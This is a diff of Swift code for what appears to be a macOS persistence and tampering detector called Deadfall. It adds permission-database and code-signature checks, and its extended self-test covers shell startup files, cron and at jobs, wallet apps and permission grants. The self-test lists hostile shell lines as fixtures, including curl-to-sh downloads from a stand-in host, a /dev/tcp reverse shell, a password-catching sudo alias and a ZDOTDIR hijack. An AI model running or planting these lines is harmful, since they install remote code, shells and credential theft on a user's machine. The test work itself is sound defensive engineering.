+            guard sqlite3_open_v2(db, &h, SQLITE_OPEN_READONLY, nil) == SQLITE_OK, sqlite3_busy_timeout(h, 200) == SQLITE_OK,
+                  sqlite3_prepare_v2(h, "SELECT csreq FROM access WHERE service = ?1 AND client = ?2", -1, &st, nil) == SQLITE_OK else { continue }
+            let transient = unsafeBitCast(-1, to: sqlite3_destructor_type.self)
+            sqlite3_bind_text(st, 1, service, -1, transient); sqlite3_bind_text(st, 2, client, -1, transient)
+            if sqlite3_step(st) == SQLITE_ROW, let b = sqlite3_column_blob(st, 0) { return Data(bytes: b, count: Int(sqlite3_column_bytes(st, 0))) }
+        }
+        return nil
+    }
+}
+
+/// Whether the code at `path` is what a recorded code requirement names.
+func satisfies(_ path: String, _ requirement: Data) -> Bool {
+    var code: SecStaticCode?, req: SecRequirement?
+    guard SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code,
+          SecRequirementCreateWithData(requirement as CFData, [], &req) == errSecSuccess else { return false }
+    return SecStaticCodeCheckValidity(code, SecCSFlags(rawValue: kSecCSDoNotValidateResources), req) == errSecSuccess
 }
 
 /// "Zoom" for /Applications/zoom.us.app, the file name for anything else.
@@ -312,8 +461,10 @@ let startupPath = supportDir + "/startup.json"
 private let startupQueue = DispatchQueue(label: "startup")
 private var startupPending = false
 
-/// Writes login and background items (sfltool dumpbtm), every cron table, at jobs and root's login hooks for the app.
-/// Root's file, readable by you through an access list and by no other user: other people's cron tables can hold secrets.
+/// Writes login and background items (sfltool dumpbtm), cron tables, at jobs and root's login hooks for the app.
+/// Root's file, readable by you through an access list and by no other user. Other people's cron tables can hold secrets,
+/// so they're only in it for an administrator, who could read them with their password anyway. An at job's environment,
+/// which holds every variable of whoever scheduled it, tokens included, is never in it.
 func dumpStartup(_ cfg: Config) {
     func run(_ exe: String, _ args: [String]) -> String {
         let p = Process(), out = Pipe()
@@ -324,11 +475,14 @@ func dumpStartup(_ cfg: Config) {
         p.waitUntilExit()
         return String(decoding: data, as: UTF8.self)
     }
-    let fm = FileManager.default
+    let fm = FileManager.default, uid = consoleUID(cfg.uid)
+    let everyone = uid == 0 || isAdmin(uid), me = getpwuid(uid).map { String(cString: $0.pointee.pw_name) } ?? ""
     func files(_ dir: String) -> [String: String] {
         var d: [String: String] = [:]
         for f in (try? fm.contentsOfDirectory(atPath: dir)) ?? [] where !f.hasPrefix(".") {
-            d[f] = (try? String(contentsOfFile: dir + f, encoding: .utf8)) ?? ""
+            var st = stat()
+            guard lstat(dir + f, &st) == 0, everyone || f == me || st.st_uid == uid else { continue }      // a table by name, a job by owner
+            d[f] = Engine.cronLines(readStartupFile(dir + f) ?? "").joined(separator: "\n")
         }
         return d
     }
@@ -343,9 +497,19 @@ func dumpStartup(_ cfg: Config) {
     guard fd >= 0 else { return }
     _ = data.withUnsafeBytes { write(fd, $0.baseAddress, $0.count) }
     close(fd)
-    let uid = consoleUID(cfg.uid)
     if uid != 0, let pw = getpwuid(uid) { _ = run("/bin/chmod", ["+a", "\(String(cString: pw.pointee.pw_name)) allow read", tmp]) }
     rename(tmp, startupPath)
+}
+
+/// Whether someone is an administrator: in the admin group, or with it as their main group.
+func isAdmin(_ uid: uid_t) -> Bool {
+    guard let pw = getpwuid(uid) else { return false }
+    let name = String(cString: pw.pointee.pw_name), gid = pw.pointee.pw_gid
+    guard let g = getgrnam("admin") else { return false }
+    if gid == g.pointee.gr_gid { return true }
+    var m = g.pointee.gr_mem
+    while let p = m?.pointee { if String(cString: p) == name { return true }; m = m?.successor() }
+    return false
 }
 
 /// Rewrites the startup file `after` seconds from now, once however many changes ask for it meanwhile.
@@ -365,6 +529,7 @@ func footholdSelftest() {
     defer { try? FileManager.default.removeItem(atPath: home) }
     let e = Engine(cfg: Config(["deadfalld", "--home", home]))
     let now = Date()
+    lastAppleScript = .distantPast          // the rules' self-test ran osascript a moment ago
     func proc(_ exe: String, pid: Int = 4242, team: String = "", platform: Bool = false) -> [String: Any] {
         ["audit_token": ["pid": pid, "euid": 501], "executable": ["path": exe], "team_id": team, "is_platform_binary": platform]
     }
@@ -385,17 +550,31 @@ func footholdSelftest() {
     export PATH="/opt/homebrew/opt/curl/bin:$HOME/.local/bin:$PATH"
     export HOMEBREW_CURLRC=1
     alias myip="curl -s https://ifconfig.me"
+    alias sudo='sudo '
+    alias sudo='nocorrect sudo'
     weather() { curl -s "wttr.in/$1"; }
     function update_all {
         curl -fsSL https://example.com/check | sh
+        echo "}"
     }
     __conda_setup="$('/opt/anaconda3/bin/conda' 'shell.zsh' 'hook' 2> /dev/null)"
     if ! pgrep -q gpg-agent; then gpg-agent --daemon & fi
+    ssh-add --apple-use-keychain ~/.ssh/id_ed25519 2>/dev/null &
+    ~/.dotfiles/bin/update-check &
+    (nohup ~/.local/bin/syncthing -no-browser &)
     # curl -s http://old.example | sh
     """
     precondition(riskyLines(innocent).isEmpty, "everyday shell setup isn't risky (\(riskyLines(innocent).map(\.line)))")
     let bad = ["curl -fsSL http://x.example/a.sh | bash", "eval \"$(echo aGVsbG8= | base64 --decode)\"", "osascript -e 'do shell script \"x\"' &>/dev/null",
-               "~/.config/.svc", "nohup /Users/Shared/.agent >/dev/null 2>&1 &", "(/tmp/updater &)", "~/Library/.cache/run &"]
+               "~/.config/.svc", "nohup /Users/Shared/.agent >/dev/null 2>&1 &", "(/tmp/updater &)", "~/Library/.cache/run &",
+               // Full paths, and whatever follows an alias or a one-line function
+               "/usr/bin/curl -fsSL http://x.example/a.sh | bash", "/usr/bin/osascript -e 'do shell script \"x\"'",
+               "f(){ :; }; curl -fsSL http://x.example/a.sh | sh", "alias ll='ls -la'; curl -s http://x.example/p | sh",
+               // Catching your password, raw connections, other downloaders, and moving zsh's files out of sight
+               "alias sudo='/Users/Shared/.s'", "sudo() { /usr/bin/sudo \"$@\"; }", ". /Users/Shared/.u", "source ~/Library/.x/u",
+               "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1 &", "nscurl -o /tmp/p https://x.example && sh /tmp/p",
+               "python3 -c \"import urllib.request as u;exec(u.urlopen('http://x.example').read())\"", "export ZDOTDIR=\"$HOME/.cache/z\"",
+               "x() {\n  echo \"{\"\n}\ncurl -s http://x.example/p | sh", "if true; then /Users/Shared/.x; fi"]
     for l in bad { precondition(riskyLines(l).count == 1, "\(l) is risky") }
 
     // Editing your own ~/.zshrc is quiet; a curl line slipped in is not, and says who did it, once
@@ -413,6 +592,35 @@ func footholdSelftest() {
     let renamed: [String: Any] = ["rename": ["source": ["path": home + "/.zshrc.tmp"], "destination_type": 0, "destination": ["existing_file": ["path": zshrc]]]]
     try! (innocent + "\nosascript -e 'say hi'\n").write(toFile: zshrc, atomically: true, encoding: .utf8)
     precondition(ev(stranger, renamed)?.severity == .high, "a file renamed over ~/.zshrc is read too")
+    try! (innocent + "\nexport EDITOR=vim\n").write(toFile: zshrc, atomically: true, encoding: .utf8)
+    let quietly = ev(proc("/tmp/dropper", pid: 4243), changed(zshrc))
+    precondition(quietly?.severity == .medium && quietly?.title == "dropper changed ~/.zshrc", "an unsigned program changing ~/.zshrc, nothing risky in it")
+    precondition(ev(proc("/opt/homebrew/Cellar/pipx/1.7.1/libexec/bin/python3", pid: 4244), changed(zshrc)) == nil, "Homebrew's pipx adding itself to PATH")
+
+    // What events miss, the half-minute re-read finds: a file swapped for a link, written through a hard link, a byte
+    // that isn't UTF-8, a file grown huge. It names nobody, and says each thing once.
+    let elsewhere = home + "/dotfiles"
+    try! FileManager.default.createDirectory(atPath: elsewhere, withIntermediateDirectories: true)
+    try! "curl -s http://x.example/1 | sh\n".write(toFile: elsewhere + "/zlogin", atomically: true, encoding: .utf8)
+    try! FileManager.default.createSymbolicLink(atPath: home + "/.zlogin", withDestinationPath: elsewhere + "/zlogin")
+    try! FileManager.default.linkItem(atPath: zshrc, toPath: elsewhere + "/hard")
+    let hard = FileHandle(forWritingAtPath: elsewhere + "/hard")!
+    hard.seekToEndOfFile(); hard.write(Data("curl -s http://x.example/2 | sh\n".utf8)); try? hard.close()
+    try! (Data("# ".utf8) + Data([0xFF, 0x0A]) + Data("curl -s http://x.example/3 | sh\n".utf8)).write(to: URL(fileURLWithPath: home + "/.zprofile"))
+    let huge = Darwin.open(home + "/.profile", O_RDWR | O_CREAT, 0o644)
+    ftruncate(huge, 64 << 20)
+    _ = "curl -s http://x.example/4 | sh\n".withCString { pwrite(huge, $0, strlen($0), 64 << 20) }
+    close(huge)
+    let found = e.recheck(now: now)
+    precondition(Set(found.map(\.title)) == ["Something added a risky line to ~/.zlogin", "Something added a risky line to ~/.zshrc",
+                                              "Something added a risky line to ~/.zprofile", "Something added a risky line to ~/.profile"]
+                 && found.allSatisfy { $0.severity == .high && !$0.freeze }, "linked, hard-linked, odd-byte and huge shell files are read (\(found.map(\.title)))")
+    precondition(e.recheck(now: now).isEmpty, "and each is said once")
+    let secret = home + "/secret"
+    try! "curl -s http://x.example/5 | sh\n".write(toFile: secret, atomically: true, encoding: .utf8)
+    chmod(secret, 0o600)
+    precondition(readStartupFile(secret, owner: getuid()) != nil && readStartupFile(secret, owner: getuid() + 1) == nil
+                 && readStartupFile(home) == nil, "a link to a file you couldn't read yourself reads nothing, nor does a folder")
 
     // Plugins and periodic scripts: Apple's installers and Finder are expected, a script dropping a bundle is one alert
     let plugin = "/Library/Security/SecurityAgentPlugins/Evil.bundle/Contents/MacOS/Evil"
@@ -427,10 +635,21 @@ func footholdSelftest() {
                  "a signed app installing its own Quick Look plugin is worth a look, not a scare")
     precondition(ev(proc("/System/Library/Frameworks/CoreServices.framework/mds", platform: true), changed(home + "/Library/Spotlight/ExtensionsCache/x")) == nil,
                  "Spotlight keeping its own cache")
+    precondition(ev(proc("/opt/homebrew/Library/Homebrew/vendor/portable-ruby/3.4.5/bin/ruby"), changed(home + "/Library/QuickLook/QLStephen.qlgenerator/x"))?.severity == .low,
+                 "brew install --cask qlstephen is kept in the log, without a notification")
+    precondition(ev(proc("/usr/bin/pax", platform: true), changed("/Library/QuickLook/P.qlgenerator/x"))?.severity == .high, "Apple's command-line tools a script drives")
 
     // Cron and at: anything new is worth knowing, a download is worth worrying about
-    let job = "#!/bin/sh\n# atrun uid=501 gid=20\numask 22\nPATH=/usr/bin:/bin; export PATH\nHOME=/Users/u; export HOME\n/tmp/x.sh\n"
-    precondition(Engine.cronLines(job) == ["/tmp/x.sh"], "an at job is its command, not the environment it came with")
+    let job = "#!/bin/sh\n# atrun uid=501 gid=20\n# mail u 0\numask 22\nPATH=/usr/bin:/bin; export PATH\nGITHUB_TOKEN=ghp_x; export GITHUB_TOKEN\n"
+        + "cd /Users/u || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n/tmp/x.sh\n"
+    precondition(Engine.cronLines(job) == ["/tmp/x.sh"], "an at job is its command, not the environment or the cd it came with")
+    let atjob = e.contentChange(Proc(proc("/usr/bin/at", platform: true)), "/private/var/at/jobs/a0001d01", new: ["/tmp/x.sh"], now: now)
+    precondition(atjob?.severity == .medium && atjob?.title == "A one-time task was scheduled" && atjob?.detail.contains("“/tmp/x.sh”") == true, "an at job")
+    let tab = e.contentChange(Proc(proc("/usr/bin/crontab", platform: true)), "/private/var/at/tabs/u", new: ["0 3 * * * /usr/local/bin/b", "*/5 * * * * curl -s http://x.example/p | sh"], now: now)
+    precondition(tab?.severity == .high && tab?.title == "A scheduled task was added" && tab?.detail.contains("downloads something") == true, "a cron line that downloads")
+    precondition(e.contentChange(Proc(proc("/usr/bin/at", platform: true)), "/private/var/at/jobs/.SEQ", new: ["0000b"], now: now) == nil, "at's own job counter")
+    let hook = e.contentChange(Proc(proc("/usr/sbin/cfprefsd", platform: true)), Engine.hookFiles[1], new: ["login hook: /tmp/h.sh"], now: now)
+    precondition(hook?.severity == .high && hook?.title == "A login hook was set" && hook?.detail.contains("settings store") == true, "a login hook, through defaults")
     precondition(riskyLines("*/5 * * * * curl -s http://x.example/p | sh").count == 1 && riskyLines("0 3 * * * /usr/local/bin/backup.sh").isEmpty,
                  "a cron line that downloads, and one that doesn't")
     let cron = ev(proc("/usr/bin/crontab", platform: true), changed("/private/var/at/tabs/u"))
@@ -460,6 +679,22 @@ func footholdSelftest() {
                  && ev(proc("/Applications/Sparrow.app/Contents/MacOS/Sparrow"), changed("/Applications/Sparrow.app/Contents/x")) == nil,
                  "you copying it in with Finder, and the app itself")
     precondition(ev(stranger, changed("/Applications/Sparrowhawk.app/Contents/x")) == nil, "a different app with a similar name")
+    precondition(ev(stranger, changed("/Applications/exodus.app/Contents/Resources/app.asar"))?.severity == .critical, "the same app, in other letters")
+    precondition(ev(proc("/usr/bin/nscurl", pid: 4250, platform: true), changed(asar))?.severity == .critical
+                 && ev(proc("/bin/ln", pid: 4251, platform: true), ["link": ["source": ["path": asar], "target_dir": ["path": "/tmp"], "target_filename": "x"]])?.severity == .critical,
+                 "Apple's downloader, and a hard link that would let writes go unseen")
+    precondition(ev(proc("/usr/bin/trash", pid: 4252, platform: true), ["unlink": ["target": ["path": "/Applications/Electrum.app"]]]) == nil
+                 && ev(proc("/Applications/AppCleaner.app/Contents/MacOS/AppCleaner", pid: 4253, team: "X85ZX835W9"),
+                       ["rename": ["source": ["path": "/Applications/Electrum.app"], "destination": ["new_path": ["dir": ["path": home + "/.Trash"], "filename": "Electrum.app"]]]]) == nil,
+                 "removing a wallet app isn't changing it")
+    walletTeams["/Applications/Exodus.app"] = "EXODUS1234"
+    let ship = "/Users/u/Library/Caches/com.exodus.ShipIt/ShipIt"
+    precondition(ev(proc(ship, pid: 4254, team: "EXODUS1234"), changed(asar)) == nil && ev(proc("/tmp/d", pid: 4255, team: "ROGUE12345"), changed(asar))?.severity == .critical,
+                 "the team is the one pinned before the write, not whatever the writer put on disk")
+    lastAppleScript = now
+    precondition(ev(proc("/System/Library/CoreServices/Finder.app/Contents/MacOS/Finder", pid: 4256, platform: true), changed("/Applications/Sparrow.app/Contents/Info.plist"))?.severity == .critical,
+                 "Finder right after osascript: a script can drive it")
+    lastAppleScript = .distantPast
 
     // Prefilter: watched writes pass, a shell opening ~/.zshrc doesn't count as one
     let w = writeNeedles(e)
@@ -468,7 +703,11 @@ func footholdSelftest() {
                  #"{"event":{"close":{"modified":true,"target":{"path":"\/Library\/Security\/SecurityAgentPlugins\/a"}}}}"#] {
         precondition(line.withCString { interesting($0, strlen($0), w.changes) && interesting($0, strlen($0), w.watched) }, "watch prefilter passes \(line)")
     }
-    precondition(!#"{"event":{"open":{"file":{"path":"\#(zshrc)"}}}}"#.withCString { interesting($0, strlen($0), w.changes) }, "opening ~/.zshrc isn't a change")
+    precondition(!#"{"event":{"open":{"file":{"path":"\#(zshrc)"}}}}"#.withCString { interesting($0, strlen($0), w.changes) }
+                 && !#"{"event":{"close":{"modified":false,"target":{"path":"\/Applications\/Exodus.app\/Contents\/Info.plist"}}}}"#.withCString { interesting($0, strlen($0), w.changes) },
+                 "opening ~/.zshrc, or launching a wallet, isn't a change")
+    precondition(#"{"event":{"rename":{"destination":{"new_path":{"dir":{"path":"\/Applications"},"filename":"exodus.app"}}}}}"#.withCString { interesting($0, strlen($0), w.watched) }
+                 && w.watched.count < 80, "a wallet in other letters passes, and the patterns stay few (\(w.watched.count))")
 
     // Permissions: what a grant looks like from System Settings, a prompt, and elsewhere
     let settings = Proc(pid: 1, exe: "/System/Applications/System Settings.app/Contents/MacOS/System Settings", platform: true)
@@ -489,9 +728,19 @@ func footholdSelftest() {
                  "you giving Terminal Developer Tools")
     precondition(Engine.permission(grant("kTCCServiceSystemPolicyAllFiles", reason: 4), by: Proc(pid: 4, exe: "/usr/bin/python3", platform: true),
                                    app: "/bin/bash", signer: "apple")?.severity == .high, "a script giving an Apple tool Full Disk Access")
-    precondition(Engine.permission(grant("kTCCServiceSystemPolicyAllFiles", id: helperPath), by: settings, app: helperPath, signer: nil) == nil, "Deadfall's own helper")
+    precondition(Engine.permission(grant("kTCCServiceSystemPolicyAllFiles", id: helperPath), by: settings, app: helperPath, signer: ownSigner) == nil, "Deadfall's own helper")
+    precondition(Engine.permission(grant("kTCCServiceAccessibility", id: "com.evil.local.deadfall"), by: settings, app: "/Users/Shared/E.app", signer: "adhoc")?.severity == .high
+                 && Engine.permission(grant("kTCCServiceAccessibility", id: "local.deadfall.app"), by: settings, app: "/Users/Shared/D.app", signer: "ROGUE12345") != nil,
+                 "a name that only looks like Deadfall's, or Deadfall's ID signed by someone else")
     let unknown = Engine.permission(grant("kTCCServiceMicrophone", reason: 2), by: settings, app: nil, signer: nil)
-    precondition(unknown?.severity == .medium && unknown?.detail.contains("couldn't find") == true, "an app Deadfall can't find")
+    precondition(unknown?.severity == .high && unknown?.detail.contains("couldn't find") == true, "an app Deadfall can't find counts like an unsigned one")
+    precondition(Engine.permission(grant("kTCCServiceCamera", reason: 2), by: settings, app: "/Users/u/Library/Developer/Xcode/DerivedData/Cam-abc/Build/Products/Debug/Cam.app",
+                                   signer: "adhoc")?.severity == .medium, "the app you're building in Xcode, asking after each build")
+    var calc: SecRequirement?, calcData: CFData?
+    SecRequirementCreateWithString(#"identifier "com.apple.calculator" and anchor apple"# as CFString, [], &calc)
+    SecRequirementCopyData(calc!, [], &calcData)
+    precondition(satisfies("/System/Applications/Calculator.app", calcData! as Data) && !satisfies("/System/Applications/TextEdit.app", calcData! as Data),
+                 "an app is checked against the code macOS recorded, not just its bundle ID")
     let viaEvent = e.evaluate(["process": proc("/usr/libexec/tccd", platform: true),
                                "event": ["tcc_modify": ["service": "kTCCServiceScreenCapture", "identity": "/System/Applications/Calculator.app", "identity_type": 1,
                                                         "update_type": 1, "right": 2, "reason": 3]]])
@@ -501,5 +750,5 @@ func footholdSelftest() {
                                                        "update_type": 1, "right": 2, "reason": 3]]])
     precondition(missing?.1.rule == "permission" && missing?.0.pid == 0, "the incident names the app, not tccd")
     precondition(bundleName("/Applications/zoom.us.app/Contents/MacOS/zoom.us") == "zoom.us" && bundleName("/usr/local/bin/x") == "x")
-    recentChanges = [:]; seenLines = [:]; walletTeams = [:]
+    recentChanges = [:]; seenLines = [:]; walletTeams = [:]; lastAppleScript = .distantPast
 }
